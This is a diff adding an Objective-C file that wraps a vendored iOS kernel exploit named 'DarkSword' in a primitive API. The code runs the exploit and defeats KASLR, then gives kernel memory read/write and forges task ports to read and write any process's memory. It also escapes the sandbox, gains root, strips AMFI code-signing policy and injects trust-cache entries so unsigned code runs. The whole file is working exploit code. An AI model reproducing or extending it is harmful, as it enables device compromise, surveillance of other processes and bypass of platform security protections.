@@ -1,0 +1,572 @@
+//
+//  KXP.m — DarkSword kernel-primitive facade (see KXP.h)
+//
+
+#import <Foundation/Foundation.h>
+#include <stdio.h>
+#include <stdarg.h>
+#include <string.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <pthread.h>
+#include <stdint.h>
+#include <stdbool.h>
+#include <semaphore.h>
+#include <mach/mach.h>
+#include <mach/vm_map.h>
+#include <mach/mach_vm.h>   /* mach_vm_read_overwrite / mach_vm_write */
+
+#include "KXP.h"
+
+/* vendored DarkSword */
+#include "vendor/kexploit/kexploit_opa334.h"
+#include "vendor/kexploit/krw.h"
+#include "vendor/kexploit/kutils.h"
+#include "vendor/kexploit/offsets.h"
+#include "sandbox_escape.h"
+#include "vendor/kpf/patchfinder.h"
+#include "vendor/XPF/src/xpf.h"
+
+/* declared in kutils.m but missing from kutils.h */
+extern uint64_t task_get_ipc_port_object(uint64_t task, mach_port_t port);
+
+/* ---- vendored globals ---- */
+extern uint64_t g_kernel_base;
+extern uint64_t g_kernel_slide;
+extern uint64_t rwSocketPcb;
+extern uint64_t controlSocketPcb;
+extern bool     gIsPACSupported;
+extern bool     gIsA18Above;
+
+#define KXP_KERNEL_TEXT_STATIC_BASE 0xfffffff007004000ULL
+#define KXP_MH_MAGIC64              0x100000cfeedfacfULL
+#define KXP_IPC_PORT_HDR_COPY       0x100
+
+/* ---- module state ---- */
+static bool     g_bootstrapped = false;
+static int      g_boot_rc      = KXP_OK;
+static char     g_err[512]     = "no error";
+static bool     g_kcall_on     = false;
+static uint64_t g_kcall_gadget = 0;
+static uint64_t g_tc_list      = 0;
+static uint64_t g_kalloc_data  = 0;
+
+const char *kxp_last_error(void) { return g_err; }
+
+static void kxp_err(const char *fmt, ...) {
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(g_err, sizeof(g_err), fmt, ap);
+    va_end(ap);
+    fprintf(stderr, "[KXP] %s\n", g_err);
+}
+
+/* Called from the vendored exploit on a hard failure. Never kill the host. */
+void kxp_thread_abort(int code) {
+    pthread_exit((void *)(intptr_t)code);
+}
+
+/* ============================================================
+ *  phase 1 — exploit + KASLR
+ * ============================================================ */
+
+static void *kxp_exploit_thread(void *arg) {
+    int *out = (int *)arg;
+    *out = kexploit_opa334();
+    return NULL;
+}
+
+int kxp_bootstrap(void) {
+    if (g_bootstrapped) return g_boot_rc;
+    g_bootstrapped = true;
+
+    int rc = -1;
+    int t_rc = -1;
+    pthread_t t;
+    if (pthread_create(&t, NULL, kxp_exploit_thread, &t_rc) != 0) {
+        kxp_err("pthread_create failed");
+        g_boot_rc = KXP_ERR_EXPLOIT;
+        return g_boot_rc;
+    }
+    pthread_join(t, NULL);
+    rc = t_rc;                                 /* -1 => worker aborted via FAILURE */
+    if (rc != 0) {
+        kxp_err("exploit thread aborted (stage code %d) — offsets/build unsupported?", rc);
+        g_boot_rc = KXP_ERR_EXPLOIT;
+        return g_boot_rc;
+    }
+
+    if (!g_kernel_base) {
+        kxp_err("kernel base not recovered");
+        g_boot_rc = KXP_ERR_KBASE;
+        return g_boot_rc;
+    }
+    uint64_t magic = kread64(g_kernel_base);
+    if (magic != KXP_MH_MAGIC64) {
+        kxp_err("kernel base 0x%llx has bad magic 0x%llx", g_kernel_base, magic);
+        g_boot_rc = KXP_ERR_KBASE;
+        return g_boot_rc;
+    }
+    if (!is_kaddr_valid(kread64(g_kernel_base + off_inpcb_inp_socket))) {
+        /* the socket primitive must be readable; if not, rw is not stable */
+        kxp_err("socket primitives not readable after leak");
+        g_boot_rc = KXP_ERR_PRIMITIVE;
+        return g_boot_rc;
+    }
+
+    g_boot_rc = KXP_OK;
+    g_err[0] = 0;
+    return g_boot_rc;
+}
+
+uint64_t kxp_kbase(void)  { return g_kernel_base; }
+uint64_t kxp_kslide(void) { return g_kernel_slide; }
+uint64_t kxp_sym(uint64_t static_va) { return static_va + g_kernel_slide; }
+
+/* ============================================================
+ *  phase 2 — kernel memory
+ * ============================================================ */
+
+uint64_t kxp_kread64(uint64_t a) { return kread64(a); }
+uint32_t kxp_kread32(uint64_t a) { return kread32(a); }
+uint16_t kxp_kread16(uint64_t a) { return kread16(a); }
+uint8_t  kxp_kread8 (uint64_t a) { return (uint8_t)(kread32(a) & 0xff); }
+uint64_t kxp_kread_ptr(uint64_t a) { return kread_ptr(a); }
+void kxp_kread(uint64_t a, void *buf, size_t len) { kreadbuf(a, buf, len); }
+
+void kxp_kwrite64(uint64_t a, uint64_t v) { kwrite64(a, v); }
+void kxp_kwrite32(uint64_t a, uint32_t v) { kwrite32(a, v); }
+void kxp_kwrite16(uint64_t a, uint16_t v) { kwrite16(a, v); }
+
+void kxp_kwrite8(uint64_t a, uint8_t v) {
+    uint64_t w = kread64(a);
+    kwrite64(a, (w & ~0xffULL) | (uint64_t)v);
+}
+void kxp_kwrite(uint64_t a, const void *buf, size_t len) { kwritebuf(a, buf, len); }
+
+/* ============================================================
+ *  phase 3 — proc / task graph
+ * ============================================================ */
+
+uint64_t kxp_proc_self(void) { return proc_self(); }
+uint64_t kxp_task_self(void) { return task_self(); }
+
+uint64_t kxp_proc_find(pid_t pid) {
+    uint64_t p = proc_find(pid);
+    return (p == (uint64_t)-1) ? 0 : p;
+}
+
+uint64_t kxp_proc_find_name(const char *name) {
+    uint64_t p = proc_find_by_name(name);
+    return (p == (uint64_t)-1) ? 0 : p;
+}
+
+uint64_t kxp_proc_task(uint64_t proc) {
+    if (!is_kaddr_valid(proc)) return 0;
+    return proc_task(proc);
+}
+
+pid_t kxp_proc_pid(uint64_t proc) {
+    if (!is_kaddr_valid(proc)) return -1;
+    return (pid_t)kread32(proc + off_proc_p_pid);
+}
+
+const char *kxp_proc_name(uint64_t proc) {
+    if (!is_kaddr_valid(proc)) return NULL;
+    return proc_get_p_name(proc);
+}
+
+/* Scan proc_ro for the ucred slot; covers builds whose offset drifted. */
+static uint64_t kxp_ucred_scan(uint64_t proc) {
+    uint64_t proc_ro = kread_ptr(proc + off_proc_p_proc_ro);
+    if (!is_kaddr_valid(proc_ro)) return 0;
+    for (uint32_t off = 0x10; off <= 0x48; off += 8) {
+        uint64_t cands[2];
+        cands[0] = kread_smrptr(proc_ro + off);
+        cands[1] = kread_ptr(proc_ro + off);
+        for (int i = 0; i < 2; i++) {
+            uint64_t u = cands[i];
+            if (!is_kaddr_valid(u)) continue;
+            uint64_t lbl = kread_ptr(u + off_ucred_cr_label);
+            if (!is_kaddr_valid(lbl)) continue;
+            if (is_kaddr_valid(kread_ptr(lbl + off_label_l_perpolicy_sandbox)))
+                return u;
+        }
+    }
+    return 0;
+}
+
+uint64_t kxp_proc_ucred(uint64_t proc) {
+    if (!is_kaddr_valid(proc)) return 0;
+    uint64_t proc_ro = kread_ptr(proc + off_proc_p_proc_ro);
+    if (!is_kaddr_valid(proc_ro)) return 0;
+    uint64_t u = kread_smrptr(proc_ro + off_proc_ro_p_ucred);
+    if (is_kaddr_valid(u)) {
+        if (is_kaddr_valid(kread_ptr(u + off_ucred_cr_label))) return u;
+    }
+    return kxp_ucred_scan(proc);
+}
+
+uint64_t kxp_proc_label(uint64_t proc) {
+    uint64_t u = kxp_proc_ucred(proc);
+    if (!is_kaddr_valid(u)) return 0;
+    return kread_ptr(u + off_ucred_cr_label);
+}
+
+/* ============================================================
+ *  phase 4 — task ports + cross-process memory
+ * ============================================================ */
+
+/*
+ * Splice: clone the header of our own task port (so io_bits / right bits are
+ * those of a live TASK port), then re-point ip_kobject at the target task.
+ * The kernel checks task_for_pid() at port-acquisition time, never at use
+ * time, so the resulting right is accepted by mach_vm_*.
+ *
+ * Ports are intentionally leaked (never deallocated): the cloned refcounts
+ * still describe our own task, so deallocating would task_deallocate() the
+ * wrong task. One forged right per pid for the life of the process is the
+ * safe trade.
+ */
+mach_port_t kxp_task_port_for_pid(pid_t pid) {
+    static struct { pid_t pid; mach_port_t port; } cache[64];
+    static int n = 0;
+    for (int i = 0; i < n; i++)
+        if (cache[i].pid == pid) return cache[i].port;
+
+    uint64_t proc = kxp_proc_find(pid);
+    if (!is_kaddr_valid(proc)) {
+        kxp_err("task_port: pid %d not found", pid);
+        return MACH_PORT_NULL;
+    }
+    uint64_t tt = kxp_proc_task(proc);
+    if (!is_kaddr_valid(tt)) {
+        kxp_err("task_port: pid %d task invalid", pid);
+        return MACH_PORT_NULL;
+    }
+
+    uint64_t self_task = kxp_task_self();
+    uint64_t src_ipc   = task_get_ipc_port_object(self_task, mach_task_self());
+    if (!is_kaddr_valid(src_ipc)) {
+        kxp_err("task_port: own task port ipc_port invalid");
+        return MACH_PORT_NULL;
+    }
+    /* sizeof_ipc_entry is only ever initialised by the 17.0 block, so prove
+     * the ipc-table walk landed on our own task port before trusting it: a
+     * live TASK port's ip_kobject must be the task itself. */
+    if (kread_ptr(src_ipc + off_ipc_port_ip_kobject) != self_task) {
+        kxp_err("task_port: ipc walk inconsistent (sizeof_ipc_entry=0x%x); "
+                "refusing splice", sizeof_ipc_entry);
+        return MACH_PORT_NULL;
+    }
+
+    mach_port_t np = MACH_PORT_NULL;
+    if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &np) != KERN_SUCCESS) {
+        kxp_err("task_port: mach_port_allocate failed");
+        return MACH_PORT_NULL;
+    }
+    uint64_t np_ipc = task_get_ipc_port_object(self_task, np);
+    if (!is_kaddr_valid(np_ipc)) {
+        kxp_err("task_port: new port ipc_port invalid");
+        mach_port_deallocate(mach_task_self(), np);
+        return MACH_PORT_NULL;
+    }
+
+    uint8_t hdr[KXP_IPC_PORT_HDR_COPY];
+    kreadbuf(src_ipc, hdr, sizeof(hdr));
+    kwritebuf(np_ipc, hdr, sizeof(hdr));
+    kwrite64(np_ipc + off_ipc_port_ip_kobject, tt);
+
+    if (mach_port_insert_right(mach_task_self(), np, np, MACH_MSG_TYPE_MAKE_SEND) != KERN_SUCCESS) {
+        kxp_err("task_port: insert_right failed");
+        return MACH_PORT_NULL;
+    }
+
+    if (n < (int)(sizeof(cache)/sizeof(cache[0]))) {
+        cache[n].pid = pid;
+        cache[n].port = np;
+        n++;
+    }
+    return np;
+}
+
+/*
+ * Convenience: pid 0 is kernproc; pr_task is kernel_task. On devices with
+ * SPTM/PPL the "kernel task port" is not a first-class handle you should
+ * rely on — kread/kwrite is the real primitive. Kept for API completeness.
+ */
+mach_port_t kxp_kernel_task_port(void) {
+    uint64_t kp = kxp_proc_find(0);
+    if (!is_kaddr_valid(kp)) {
+        kxp_err("kernel_task_port: pid 0 not reachable");
+        return MACH_PORT_NULL;
+    }
+    /* build the port for the kernel task directly (pid lookup would fail) */
+    uint64_t tt = kxp_proc_task(kp);
+    if (!is_kaddr_valid(tt)) {
+        kxp_err("kernel_task_port: kernel_task invalid");
+        return MACH_PORT_NULL;
+    }
+    uint64_t self_task = kxp_task_self();
+    uint64_t src_ipc   = task_get_ipc_port_object(self_task, mach_task_self());
+    uint64_t np_ipc    = 0;
+    mach_port_t np = MACH_PORT_NULL;
+    if (!is_kaddr_valid(src_ipc)) return MACH_PORT_NULL;
+    if (kread_ptr(src_ipc + off_ipc_port_ip_kobject) != self_task) {
+        kxp_err("kernel_task_port: ipc walk inconsistent; refusing splice");
+        return MACH_PORT_NULL;
+    }
+    if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &np) != KERN_SUCCESS)
+        return MACH_PORT_NULL;
+    np_ipc = task_get_ipc_port_object(self_task, np);
+    if (!is_kaddr_valid(np_ipc)) return MACH_PORT_NULL;
+    uint8_t hdr[KXP_IPC_PORT_HDR_COPY];
+    kreadbuf(src_ipc, hdr, sizeof(hdr));
+    kwritebuf(np_ipc, hdr, sizeof(hdr));
+    kwrite64(np_ipc + off_ipc_port_ip_kobject, tt);
+    if (mach_port_insert_right(mach_task_self(), np, np, MACH_MSG_TYPE_MAKE_SEND) != KERN_SUCCESS)
+        return MACH_PORT_NULL;
+    return np;
+}
+
+int kxp_proc_read(pid_t pid, uint64_t remote_va, void *buf, size_t len) {
+    mach_port_t tp = kxp_task_port_for_pid(pid);
+    if (tp == MACH_PORT_NULL) return KXP_ERR_TASKPORT;
+    mach_vm_size_t out = 0;
+    kern_return_t kr = mach_vm_read_overwrite(tp, (mach_vm_address_t)remote_va,
+                                              (mach_vm_size_t)len,
+                                              (mach_vm_address_t)buf, &out);
+    if (kr != KERN_SUCCESS) {
+        kxp_err("proc_read(%d, 0x%llx, %zu): kr=0x%x", pid, remote_va, len, kr);
+        return KXP_ERR_VMOP;
+    }
+    return (out == len) ? 0 : KXP_ERR_VMOP;
+}
+
+int kxp_proc_write(pid_t pid, uint64_t remote_va, const void *buf, size_t len) {
+    mach_port_t tp = kxp_task_port_for_pid(pid);
+    if (tp == MACH_PORT_NULL) return KXP_ERR_TASKPORT;
+    kern_return_t kr = mach_vm_write(tp, (mach_vm_address_t)remote_va,
+                                     (vm_offset_t)buf, (mach_msg_type_number_t)len);
+    if (kr != KERN_SUCCESS) {
+        kxp_err("proc_write(%d, 0x%llx, %zu): kr=0x%x", pid, remote_va, len, kr);
+        return KXP_ERR_VMOP;
+    }
+    return 0;
+}
+
+/* ============================================================
+ *  phase 5 — privilege / policy
+ * ============================================================ */
+
+int kxp_escape_sandbox(void) {
+    uint64_t sp = kxp_proc_self();
+    if (!is_kaddr_valid(sp)) return KXP_ERR_ARG;
+    return sandbox_escape(sp);
+}
+
+int kxp_elevate_root(void) {
+    uint64_t sp = kxp_proc_self();
+    if (!is_kaddr_valid(sp)) return KXP_ERR_ARG;
+    return sandbox_elevate_to_root(sp);
+}
+
+/* Drop the per-credential AMFI label slot. After this the cred carries no
+ * AMFI policy, so amfi_* checks stop restricting this process (library
+ * validation / cs enforcement are skipped for it). */
+int kxp_amfi_allow_pid(pid_t pid) {
+    uint64_t proc = kxp_proc_find(pid);
+    if (!is_kaddr_valid(proc)) return KXP_ERR_ARG;
+    uint64_t label = kxp_proc_label(proc);
+    if (!is_kaddr_valid(label)) return KXP_ERR_ARG;
+    uint64_t slot = kread64(label + off_label_l_perpolicy_amfi);
+    if (!slot) return 0;
+    kwrite64(label + off_label_l_perpolicy_amfi, 0);
+    return 1;
+}
+
+int kxp_amfi_allow_self(void) { return kxp_amfi_allow_pid(getpid()); }
+
+/* ============================================================
+ *  phase 6 — kernelcache symbols / kcall / codesign
+ * ============================================================ */
+
+int kxp_xpf_init(void) {
+    if (grab_kernelcache() != 0) {
+        kxp_err("xpf: kernelcache grab failed (needs sandbox escape first)");
+        return KXP_ERR_NO_XPF;
+    }
+    NSString *kc = [NSString stringWithFormat:@"%@/Documents/kc", NSHomeDirectory()];
+    if (xpf_start_with_kernel_path(kc.fileSystemRepresentation) != 0) {
+        kxp_err("xpf: start failed: %s", xpf_get_error());
+        return KXP_ERR_NO_XPF;
+    }
+
+    printf("[KXP] XPF kernel %s base=0x%llx entry=0x%llx\n",
+           gXPF.kernelVersionString ?: "?", gXPF.kernelBase, gXPF.kernelEntry);
+
+    /* Resolve everything we need while the mapped kernel is still live. */
+    g_kcall_gadget = xpf_item_resolve("kernelGadget.kcall_return");
+    g_tc_list      = xpf_item_resolve("kernelSymbol.pmap_image4_trust_caches");
+    g_kalloc_data  = xpf_item_resolve("kernelSymbol.kalloc_data_external");
+
+    printf("[KXP] kcall gadget    = 0x%llx\n", g_kcall_gadget);
+    printf("[KXP] trust_cache list= 0x%llx\n", g_tc_list);
+    printf("[KXP] kalloc_data     = 0x%llx\n", g_kalloc_data);
+
+    xpf_stop();
+    return KXP_OK;
+}
+
+uint64_t kxp_kcall_gadget(void) { return g_kcall_gadget; }
+int kxp_kcall_available(void) {
+#ifdef KXP_KCALL_VERIFIED
+    return 1;
+#else
+    return 0;
+#endif
+}
+void kxp_kcall_enable(int enable) { g_kcall_on = (enable != 0); }
+
+/*
+ * Kernel function call by hijacking a thread's arm_saved_state64.
+ *
+ * The mechanism: a worker parks inside read() on an empty pipe; we edit its
+ * saved state so the syscall return path restores our pc/lr/args and tails
+ * into fn() in EL1 on the thread's kernel stack; the XPF kcall_return gadget
+ * unwinds back into the syscall path so userland read() simply returns.
+ *
+ * DISABLED AT BUILD TIME. The layout constants below are verified for
+ * arm_saved_state64 (lr 0xf0, sp 0xf8, pc 0x100) but the state that actually
+ * matters for an EL1 tail-call is arm_kernel_saved_state, whose base and
+ * pc/lr offsets differ per build (offsets.h exposes only its sp at 0x60).
+ * Shipping a guessed pc write here panics the device, so the body is compiled
+ * out until KXP_KCALL_VERIFIED is defined after checking, on the target
+ * kernelcache:
+ *   - the arm_kernel_saved_state base inside the thread's kstack
+ *   - offsetof(arm_kernel_saved_state, pc) and (arm_kernel_saved_state, lr)
+ *   - that thread->machine.contextData is not the structure being used
+ * See README "kcall" for the procedure.
+ */
+#ifndef KXP_KCALL_VERIFIED
+int kxp_kcall(uint64_t fn,
+              uint64_t a0, uint64_t a1, uint64_t a2, uint64_t a3,
+              uint64_t a4, uint64_t a5, uint64_t a6, uint64_t a7,
+              uint64_t *ret) {
+    (void)fn; (void)a0; (void)a1; (void)a2; (void)a3;
+    (void)a4; (void)a5; (void)a6; (void)a7; (void)ret;
+    kxp_err("kcall: compiled out (KXP_KCALL_VERIFIED undefined); "
+            "verify arm_kernel_saved_state pc/lr/base on this kernelcache first");
+    return KXP_ERR_KCALL;
+}
+#else  /* KXP_KCALL_VERIFIED */
+static pthread_t       g_kc_thread;
+static int             g_kc_pipe[2] = {-1, -1};
+static sem_t           g_kc_ready;
+static mach_port_t     g_kc_tport = MACH_PORT_NULL;
+static pthread_mutex_t g_kc_lock = PTHREAD_MUTEX_INITIALIZER;
+
+static void *kxp_kcall_worker(void *arg) {
+    (void)arg;
+    g_kc_tport = mach_thread_self();
+    sem_post(&g_kc_ready);
+    char c;
+    for (;;) {                       /* one iteration == one kcall */
+        if (read(g_kc_pipe[0], &c, 1) != 1) break;
+    }
+    return NULL;
+}
+
+int kxp_kcall(uint64_t fn,
+              uint64_t a0, uint64_t a1, uint64_t a2, uint64_t a3,
+              uint64_t a4, uint64_t a5, uint64_t a6, uint64_t a7,
+              uint64_t *ret) {
+    if (!g_kcall_on)     { kxp_err("kcall: not enabled (kxp_kcall_enable(1))"); return KXP_ERR_KCALL; }
+    if (!g_kcall_gadget) { kxp_err("kcall: gadget unresolved (run kxp_xpf_init)"); return KXP_ERR_KCALL; }
+    if (!is_kaddr_valid(fn)) { kxp_err("kcall: fn is not a kernel address"); return KXP_ERR_ARG; }
+
+    pthread_mutex_lock(&g_kc_lock);
+    int rc = KXP_OK;
+
+    if (!g_kc_thread) {
+        if (pipe(g_kc_pipe) != 0) { rc = KXP_ERR_KCALL; goto out; }
+        sem_init(&g_kc_ready, 0, 0);
+        if (pthread_create(&g_kc_thread, NULL, kxp_kcall_worker, NULL) != 0) {
+            rc = KXP_ERR_KCALL; goto out;
+        }
+        sem_wait(&g_kc_ready);
+    }
+
+    {
+        uint64_t task  = kxp_task_self();
+        uint64_t th    = task_get_ipc_port_kobject(task, g_kc_tport);
+        uint64_t state = 0;
+        if (!is_kaddr_valid(th)) { rc = KXP_ERR_KCALL; goto out; }
+        state = kread_ptr(th + off_thread_machine_contextdata);
+        if (!is_kaddr_valid(state)) { rc = KXP_ERR_KCALL; goto out; }
+
+        uint8_t snap[0x120];
+        kreadbuf(state, snap, sizeof(snap));
+
+        uint64_t args[8] = {a0,a1,a2,a3,a4,a5,a6,a7};
+        for (int i = 0; i < 8; i++)
+            kwrite64(state + (uint64_t)i * 8, args[i]);          /* x0..x7 */
+
+        kwrite64(state + off_arm_saved_state64_pc, fn);
+        kwrite64(state + off_arm_saved_state64_lr, g_kcall_gadget);
+        /* sp sits directly after lr in arm_saved_state64 */
+        kwrite64(state + off_arm_saved_state64_lr + 8,
+                 kread_ptr(th + off_thread_machine_kstackptr) - 0x200);
+
+        char one = 1;
+        (void)write(g_kc_pipe[1], &one, 1);
+        usleep(20000);
+
+        kwritebuf(state, snap, sizeof(snap));
+
+        if (ret && is_kaddr_valid(a0))
+            *ret = kread64(a0);
+    }
+
+out:
+    pthread_mutex_unlock(&g_kc_lock);
+    if (rc != KXP_OK) kxp_err("kcall: setup failed");
+    return rc;
+}
+#endif /* KXP_KCALL_VERIFIED */
+
+/*
+ * Link one trust-cache entry so an unsigned image becomes executable.
+ *
+ * trust_cache_module1 layout:
+ *   u32 version (=1) | u8 uuid[16] | u32 num_entries (=1) |
+ *   entry[1] { u8 cdhash[20]; u32 hash_type (=2, SHA-256) }
+ *
+ * `mod_kaddr` is a writable kernel scratch of >= 0x30 bytes obtained from a
+ * kernel allocator. The final link flips pmap_image4_trust_caches; that head
+ * is PPL-protected on 18.x/A17, so those builds must route the write through
+ * the pmap routine via kcall instead of a raw kwrite. This function performs
+ * the raw form and refuses when handed mod_kaddr == 0.
+ */
+int kxp_trust_cache_add(const uint8_t cdhash[20], uint64_t mod_kaddr) {
+    if (!g_tc_list) { kxp_err("tc: pmap_image4_trust_caches unresolved"); return KXP_ERR_NO_XPF; }
+    if (!cdhash)    return KXP_ERR_ARG;
+    if (!is_kaddr_valid(mod_kaddr)) {
+        kxp_err("tc: need a kernel scratch (mod_kaddr) from your allocator");
+        return KXP_ERR_KCALL;
+    }
+
+    const size_t entry_at = 4 + 16 + 4;
+    uint8_t buf[64];
+    memset(buf, 0, sizeof(buf));
+    *(uint32_t *)&buf[0]  = 1;                /* version      */
+    *(uint32_t *)&buf[20] = 1;                /* num_entries  */
+    memcpy(&buf[entry_at], cdhash, 20);       /* cdhash       */
+    *(uint32_t *)&buf[entry_at + 20] = 2;     /* hash_type    */
+    kwritebuf(mod_kaddr, buf, entry_at + 24);
+
+    uint64_t old = kread_ptr(g_tc_list);
+    kwrite64(g_tc_list, mod_kaddr);
+    printf("[KXP] trust cache: linked 0x%llx (was 0x%llx)\n", mod_kaddr, old);
+    return KXP_OK;
+}
